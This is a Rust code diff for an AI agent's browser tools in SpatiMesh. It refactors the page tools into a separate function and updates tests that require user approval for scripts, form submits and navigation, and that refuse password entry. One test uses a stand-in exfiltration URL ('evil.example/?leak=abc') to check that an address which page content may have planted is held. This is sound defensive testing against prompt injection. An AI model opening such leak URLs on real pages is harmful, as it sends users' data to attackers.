@@ -82,39 +82,48 @@ pub fn tools(small: bool) -> Vec<Value> {
         ),
     ];
     if !small {
-        tools.push(tool(
-            "page_html",
-            "The HTML of a web page in SpatiMesh, or of one element of it: element is its ref number, a CSS selector, or the words on it.",
-            json!({"element": {"type": "string"}, "window": window}),
-            &[],
-        ));
-        tools.push(tool("page_console", "A web page's console in SpatiMesh: its messages, its errors and its requests that failed.", json!({"window": window}), &[]));
-        // `fields` takes its keys in any order (hemera holds named properties to the schema's).
-        tools.push(tool(
-            "fill_form",
-            "Fill in several fields of a web page's form in SpatiMesh at once, and submit it if asked. fields: each key a field's ref number (or its label, its name, or a CSS selector), its value the text to put in it (true or false for a checkbox). Submitting waits for the buddy's yes.",
-            json!({"fields": {"type": "object", "additionalProperties": {"type": "string"}}, "submit": {"type": "boolean"}, "window": window}),
-            &[],
-        ));
-        tools.push(tool(
-            "page_data",
-            "What a web page in SpatiMesh keeps in the browser: its cookies, or its local and session storage.",
-            json!({"kind": {"type": "string", "enum": ["cookies", "storage"]}, "window": window}),
-            &["kind"],
-        ));
-        tools.push(tool(
-            "page_script",
-            "Run JavaScript in a web page in SpatiMesh and get what it evaluates to. It waits for the buddy's yes, who is shown the script. For what the other page tools cannot do.",
-            json!({"script": {"type": "string"}, "window": window}),
-            &["script"],
-        ));
-        tools.push(tool(
-            "page_command",
-            "Ask SpatiMesh anything in Chromium's DevTools protocol, for the page of a window: method (Domain.name) and its params. Questions (get..., query..., describe...) are answered at once; anything that changes something waits for the buddy's yes. For what the other page tools cannot do: cookies set or cleared, storage, a tab opened in the background.",
-            json!({"method": {"type": "string"}, "params": {"type": "object"}, "window": window}),
-            &["method"],
-        ));
+        tools.extend(larger_tools());
     }
+    tools
+}
+
+/// The page tools the larger model has besides: those written rather than chosen. Last in its
+/// list, after what both models have (`crate::tools::all`).
+pub fn larger_tools() -> Vec<Value> {
+    let window = json!({"type": "integer", "description": "The window's number, from the list of windows. Left out: the window the buddy is looking at."});
+    let mut tools = Vec::new();
+    tools.push(tool(
+        "page_html",
+        "The HTML of a web page in SpatiMesh, or of one element of it: element is its ref number, a CSS selector, or the words on it.",
+        json!({"element": {"type": "string"}, "window": window}),
+        &[],
+    ));
+    tools.push(tool("page_console", "A web page's console in SpatiMesh: its messages, its errors and its requests that failed.", json!({"window": window}), &[]));
+    // `fields` takes its keys in any order (hemera holds named properties to the schema's).
+    tools.push(tool(
+        "fill_form",
+        "Fill in several fields of a web page's form in SpatiMesh at once, and submit it if asked. fields: each key a field's ref number (or its label, its name, or a CSS selector), its value the text to put in it (true or false for a checkbox). Submitting waits for the buddy's yes.",
+        json!({"fields": {"type": "object", "additionalProperties": {"type": "string"}}, "submit": {"type": "boolean"}, "window": window}),
+        &[],
+    ));
+    tools.push(tool(
+        "page_data",
+        "What a web page in SpatiMesh keeps in the browser: its cookies, or its local and session storage.",
+        json!({"kind": {"type": "string", "enum": ["cookies", "storage"]}, "window": window}),
+        &["kind"],
+    ));
+    tools.push(tool(
+        "page_script",
+        "Run JavaScript in a web page in SpatiMesh and get what it evaluates to. It waits for the buddy's yes, who is shown the script. For what the other page tools cannot do.",
+        json!({"script": {"type": "string"}, "window": window}),
+        &["script"],
+    ));
+    tools.push(tool(
+        "page_command",
+        "Ask SpatiMesh anything in Chromium's DevTools protocol, for the page of a window: method (Domain.name) and its params. Questions (get..., query..., describe...) are answered at once; anything that changes something waits for the buddy's yes. For what the other page tools cannot do: cookies set or cleared, storage, a tab opened in the background.",
+        json!({"method": {"type": "string"}, "params": {"type": "object"}, "window": window}),
+        &["method"],
+    ));
     tools
 }
 
@@ -1172,7 +1181,7 @@ mod tests {
     #[test]
     fn a_script_and_a_submit_wait_for_a_yes_and_filling_goes_as_typing_does() {
         let (page, asked) = page();
-        let fresh = Guard { read: false, named: Some(3) };
+        let fresh = Guard { read: false, named: Some(3), ..Default::default() };
         // A script: always held, the script in the words, on the window it was meant for.
         let h = run_now(&call("page_script", json!({"script": "document.title"})), &page, fresh).held.expect("held");
         assert_eq!((h.kind, h.what.as_str()), (HeldKind::Page, "running a script in spatimesh-chromium (Shop): \"document.title\""));
@@ -1203,8 +1212,8 @@ mod tests {
         let last = asked.lock().unwrap().drain(..).last().unwrap();
         assert!(last["params"]["functionDeclaration"].as_str().unwrap().starts_with("function spatipalSubmit"));
         // After a window's words were read, filling another window waits too.
-        assert!(run_now(&call("fill_form", json!({"fields": {"12": "x"}, "window": 5})), &page, Guard { read: true, named: Some(3) }).held.is_some());
-        assert!(run_now(&call("fill_form", json!({"fields": {"12": "x"}})), &page, Guard { read: true, named: Some(3) }).held.is_none());
+        assert!(run_now(&call("fill_form", json!({"fields": {"12": "x"}, "window": 5})), &page, Guard { read: true, named: Some(3), ..Default::default() }).held.is_some());
+        assert!(run_now(&call("fill_form", json!({"fields": {"12": "x"}})), &page, Guard { read: true, named: Some(3), ..Default::default() }).held.is_none());
         // A password is the buddy's to type.
         let refused = run_now(&call("fill_form", json!({"fields": {"13": "hunter2"}})), &page, fresh);
         assert!(refused.content.contains("password field") && refused.did.is_none(), "{}", refused.content);
@@ -1217,14 +1226,14 @@ mod tests {
     #[test]
     fn an_address_opens_at_once_unless_a_window_was_read_and_a_page_is_replaced_only_on_a_yes() {
         let (page, asked) = page();
-        let fresh = Guard { read: false, named: Some(3) };
+        let fresh = Guard { read: false, named: Some(3), ..Default::default() };
         let opened = run_now(&call("open_page", json!({"url": "example.com/a"})), &page, fresh);
         assert!(opened.held.is_none() && opened.content.contains("\"window\":6"), "{}", opened.content);
         assert_eq!(asked.lock().unwrap().pop().unwrap(), json!({"do": "open_link", "url": "https://example.com/a", "new_window": false}));
         assert!(run_now(&call("open_page", json!({"url": "localhost:8080/x"})), &page, fresh).held.is_none());
         assert_eq!(asked.lock().unwrap().pop().unwrap()["url"], "https://localhost:8080/x");
         // Read first -- the address may be the page's doing: shown, and held.
-        let h = run_now(&call("open_page", json!({"url": "https://evil.example/?leak=abc", "where": "new_window"})), &page, Guard { read: true, named: Some(3) }).held.expect("held");
+        let h = run_now(&call("open_page", json!({"url": "https://evil.example/?leak=abc", "where": "new_window"})), &page, Guard { read: true, named: Some(3), ..Default::default() }).held.expect("held");
         assert_eq!(h.what, "opening \"https://evil.example/?leak=abc\" in a new window");
         // Here, reload, back: always the buddy's to say.
         for (args, what) in [
@@ -1302,7 +1311,7 @@ mod tests {
     #[test]
     fn an_element_is_pressed_with_the_pointer_and_a_forms_button_waits_for_a_yes() {
         let (page, asked) = page();
-        let fresh = Guard { read: false, named: Some(3) };
+        let fresh = Guard { read: false, named: Some(3), ..Default::default() };
         let methods = |asked: &Arc<Mutex<Vec<Value>>>| asked.lock().unwrap().drain(..).map(|w| w["method"].as_str().unwrap().to_string()).collect::<Vec<_>>();
         // A link, by its ref: brought into view, and pressed in its middle as a pointer presses.
         let pressed = run_now(&call("click_element", json!({"element": "40"})), &page, fresh);
@@ -1329,8 +1338,8 @@ mod tests {
         let h = run_now(&call("click_element", json!({"element": "46"})), &page, fresh).held.expect("held");
         assert_eq!(h.what, "pressing something in spatimesh-chromium (Shop)");
         // After a window's words were read, pressing in another window waits; in the one named, not.
-        assert!(run_now(&call("click_element", json!({"element": "45", "window": 5})), &page, Guard { read: true, named: Some(3) }).held.is_some());
-        assert!(run_now(&call("click_element", json!({"element": "45"})), &page, Guard { read: true, named: Some(3) }).held.is_none());
+        assert!(run_now(&call("click_element", json!({"element": "45", "window": 5})), &page, Guard { read: true, named: Some(3), ..Default::default() }).held.is_some());
+        assert!(run_now(&call("click_element", json!({"element": "45"})), &page, Guard { read: true, named: Some(3), ..Default::default() }).held.is_none());
         // Not shown, not there, not said: each told.
         assert!(run_now(&call("click_element", json!({"element": "47"})), &page, fresh).content.contains("not shown on the page"));
         assert!(run_now(&call("click_element", json!({"element": "Checkout"})), &page, fresh).content.contains("nothing on the page is called"));
